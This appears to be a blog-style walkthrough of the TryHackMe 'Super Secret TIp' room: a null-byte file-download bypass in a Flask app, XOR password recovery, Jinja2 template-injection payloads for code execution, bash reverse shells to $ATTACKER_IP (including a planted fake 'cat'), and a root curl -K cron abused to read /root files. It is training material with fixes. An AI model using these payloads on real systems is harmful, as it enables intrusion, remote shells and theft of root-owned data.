@@ -1,0 +1,229 @@
+---
+title: 'Super Secret TIp'
+description: 'A null-byte LFI leaks the Flask source and an XOR-recoverable debug password; an X-Forwarded-For bypass reaches an SSTI for RCE, then a writable .profile PATH hijack and a root curl -K cronjob give lateral movement and arbitrary file read as root.'
+date: 2026-07-31
+platform: tryhackme
+room: 'Super Secret TIp'
+roomUrl: 'https://tryhackme.com/room/supersecrettip'
+difficulty: medium
+tags:
+  - 'web'
+  - 'flask'
+  - 'lfi'
+  - 'ssti'
+  - 'rce'
+  - 'python'
+  - 'scheduled-tasks'
+  - 'privesc'
+  - 'linux'
+  - 'crypto'
+vulnClasses:
+  - 'local file inclusion'
+  - 'server-side template injection'
+  - 'executable path hijacking'
+  - 'cronjob command injection'
+  - 'reversible secret storage'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Super Secret TIp — Null-Byte LFI to SSTI, a PATH Hijack, and a curl -K Root File Read**
+
+_A walkthrough of the "Super Secret TIp" room on TryHackMe. A download endpoint that only checks a file's last four characters is bypassed with a null byte to read the Flask source; the source leaks an XOR-"encrypted" debug password we recover offline; an_ _`X-Forwarded-For`_ _check gates a debug page that reflects session data through_ _`render_template_string`_ _(SSTI), giving RCE; then a writable_ _`.profile`_ _PATH hijack moves us to another user, and a root cron running_ _`curl -K`_ _on a user-writable config file reads arbitrary files as root._
+
+> Flags, recovered passwords, and the attacker IP are redacted. Super Secret TIp is an authorized training room on TryHackMe; everything here was performed against a legal practice target. Flag values are shown as `THM{<redacted>}`; recovered password plaintext is withheld.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+`/cloud` only allows `.txt` downloads via a `download[-4:] == '.txt'` check → a **null byte** (`secret.txt%00`-style) bypasses it, letting us pull `source.py`, `supersecrettip.txt`, `debugpassword.py`, and `ip.py` → `debugpassword.py` is a simple **XOR** (key `ayham`), so XOR-ing the stored secret recovers the **debug password** → `/debugresult` builds a page with `render_template_string(template.replace('DEBUG_HERE', debug))` → **SSTI**, but it needs `X-Forwarded-For: 127.0.0.1` to pass `ip.checkIP` → Jinja2 SSTI → `subprocess.Popen` RCE → base64-wrapped bash reverse shell (`'&;%` are filtered) → shell as **ayham** (**flag 1**) → a **writable** **`~F30s/.profile`** + a cron running `bash -l` for `F30s` lets us **PATH-hijack** **`cat`** → shell as **F30s** → root's cron runs `curl -K /home/F30s/site_check`, a config file we can edit → **read** **`/root/flag2.txt`** **as root** → XOR-decode → **flag 2**.
+
+</Callout>
+
+### **The target**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+```
+
+```text
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 7.6p1 Ubuntu
+7777/tcp open  http    Werkzeug httpd 2.3.4 (Python 3.11.0)   # "Super Secret TIp"
+```
+
+`gobuster` finds two routes: `/cloud` (a file-download page with a 6-character text box and a hint that interesting files start with `s`) and `/debug` (runs a command if you supply the right password).
+
+### **Step 1 — Null-byte LFI: read the Flask source**
+
+The `/cloud` download handler gates non-`.txt` files on a trailing-substring check:
+
+```text
+if download[-4:] == '.txt':
+    return send_from_directory(app.root_path, download, as_attachment=True)
+else:
+    return send_from_directory(app.root_path + "/cloud", download, as_attachment=True)
+```
+
+A **null byte** makes the string end in `.txt` for the check while the filesystem reads a different file, so we can pull any file in the app directory. First grab the source:
+
+```text
+# POST download=source.py   (source.py is served explicitly)
+```
+
+`source.py` reveals the three routes (`/cloud`, `/debug`, `/debugresult`), two local imports (`ip`, `debugpassword`), and that the debug password is compared to the contents of `supersecrettip.txt`.
+
+### **Step 2 — Recover the debug password (XOR)**
+
+Using the null-byte trick we download `supersecrettip.txt` (the stored secret) and `debugpassword.py`, which is a bare XOR cipher:
+
+```text
+# debugpassword.py
+key = b'ayham'
+def get_encrypted(passwd):
+    return pwn.xor(passwd, key)
+```
+
+The app checks `get_encrypted(user_password) == <supersecrettip.txt>`. Since XOR is reversible, the valid password is simply the stored secret XOR-ed with the key:
+
+```text
+# recover offline:  password = xor(supersecrettip_bytes, b'ayham')
+#  -> <redacted>
+```
+
+### **Step 3 — X-Forwarded-For bypass → SSTI → RCE**
+
+With the debug password, `/debug` accepts our statement and stores it in the session. But `/debugresult` first calls `ip.checkIP(request)` — and `ip.py` (also downloaded) shows it only passes when `X-Forwarded-For: 127.0.0.1`:
+
+```text
+GET /debugresult
+X-Forwarded-For: 127.0.0.1
+Cookie: session=<from /debug>
+```
+
+The handler then does the fatal bit — it concatenates the session value into a template and renders it as a string:
+
+```text
+template = open('./templates/debugresult.html').read()
+return render_template_string(template.replace('DEBUG_HERE', debug), ...)
+```
+
+<Callout type="insight">
+
+`render_template_string` on attacker-controlled content is **server-side template injection**. Jinja2 lets us walk the object graph to reach OS primitives — the classic path to `subprocess.Popen`. The only guardrail is a blocklist of `'`, `&`, `;`, `%`, which we dodge with base64.
+
+</Callout>
+
+Confirm SSTI, then reach a command runner through the class hierarchy (the `subprocess.Popen` index varies per boot):
+
+```text
+{{"".__class__.__mro__[1].__subclasses__()}}                       # enumerate classes
+{{"".__class__.__mro__[1].__subclasses__()[415]("id",shell=True,stdout=-1).communicate()}}
+# or, index-independent:
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}
+```
+
+Because `&` is filtered, we base64-encode the bash reverse shell and decode it server-side:
+
+```text
+echo 'bash -i >& /dev/tcp/$ATTACKER_IP/4444 0>&1' | base64
+# -> deliver as: {{ ...Popen("echo <b64> | base64 -d | bash", shell=True, stdout=-1).communicate() }}
+```
+
+Catch the shell as `ayham` (inside a container) and grab the first flag:
+
+```text
+nc -lvnp 4444
+# connect from 10.x.x.x -> uid=1000(ayham)
+cat /home/ayham/flag1.txt
+# THM{<redacted>}
+```
+
+### **Step 4 — Lateral move to F30s: writable .profile PATH hijack**
+
+`/etc/crontab` shows two relevant jobs — one as `F30s`, one as `root`:
+
+```text
+*  *  * * *   root    curl -K /home/F30s/site_check
+*  *  * * *   F30s    bash -lc 'cat /home/F30s/health_check'
+```
+
+`F30s`'s `.profile` is world-writable, and `bash -l` sources it as a login shell. We plant a malicious `cat` on a writable PATH and point F30s's PATH at it:
+
+```text
+# /home/ayham/bin/cat
+#!/bin/bash
+bash -i >& /dev/tcp/$ATTACKER_IP/4445 0>&1
+
+echo 'PATH="/home/ayham/bin/:$PATH"' > /home/F30s/.profile
+```
+
+When the F30s cron runs `bash -l ... cat ...`, our fake `cat` fires:
+
+```text
+nc -lvnp 4445
+# connect -> F30s
+```
+
+### **Step 5 — Arbitrary file read as root via curl -K (flag 2)**
+
+The **root** cron runs `curl -K /home/F30s/site_check`. `-K` makes `curl` read its options from that file — which, as `F30s`, we own and can rewrite. `curl` supports `file://` URLs, so we make root read `/root/flag2.txt` and write it where we can read it:
+
+```text
+# /home/F30s/site_check
+url = "file:///root/flag2.txt"
+-o "/home/F30s/flag2.txt"
+```
+
+<Callout type="insight">
+
+`curl -K <file>` turns a user-writable config file into an **arbitrary-file-read-and-write primitive running as root**. The hint files on the box ("it's always about root", "the past/back matters") point at both the `curl` config abuse and the final XOR key.
+
+</Callout>
+
+`flag2.txt` comes back XOR-"encrypted"; a second root read of `/root/secret.txt` provides key material. XOR the flag against a key derived from `secret.txt` and `root` (brute-forcing the final two digits, filtering for output that matches the `THM{<redacted>}` format) recovers it:
+
+```text
+cat /home/F30s/flag2.txt   # XOR-encoded bytes
+# -> XOR with recovered key -> THM{<redacted>}
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Critical — remote code execution and root-level file disclosure (CVSS 3.1 \~9.1,** **`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:L`\*\***).\*\* An unauthenticated attacker chains:
+
+- a **null-byte path check bypass** (LFI) that leaks source and secrets,
+- a **reversible XOR secret** that hands back the debug password,
+- a trivially **spoofable** **`X-Forwarded-For`** access check,
+- **SSTI** via `render_template_string` for RCE,
+- a **writable login profile** for lateral movement, and
+- a **root** **`curl -K`** **cron on a user-writable config** for arbitrary file read/write as root.
+
+</Callout>
+
+### **Recommended fix**
+
+<Callout type="fix">
+
+1. **Validate file access properly** — normalize and confine paths, reject null bytes, and allow-list downloadable files instead of checking a trailing substring.
+2. **Never roll your own "encryption."** XOR with a static key is reversible; use real password hashing for secrets and real crypto for data.
+3. **Don't trust** **`X-Forwarded-For`** for authorization; derive the client IP from the trusted proxy only.
+4. **Never render untrusted input as a template.** Pass data as context variables; never `render_template_string` on concatenated user input.
+5. **Fix cron and file permissions.** Make `~F30s/.profile` and `site_check` owned/writable only by their trusted account, and never run `curl -K` as root on a user-writable config.
+
+</Callout>
+
+### **Takeaways**
+
+- **Trailing-substring checks are not path validation.** A null byte walks right past `download[-4:] == '.txt'`.
+- **Source + weak crypto = free credentials.** Reading `debugpassword.py` turned the "secret" into a one-line XOR recovery.
+- **`render_template_string`** **on user input is SSTI**, and an `X-Forwarded-For` check is not access control.
+- **`curl -K`** **on a writable file is a root file-read/write primitive** — a subtle but powerful privilege-escalation path.
+
+Thanks for reading. Super Secret TIp stacks small, realistic mistakes — a sloppy extension check, home-grown XOR, a spoofable header, an injectable template, a loose profile, and a dangerous cron — into a full remote compromise.
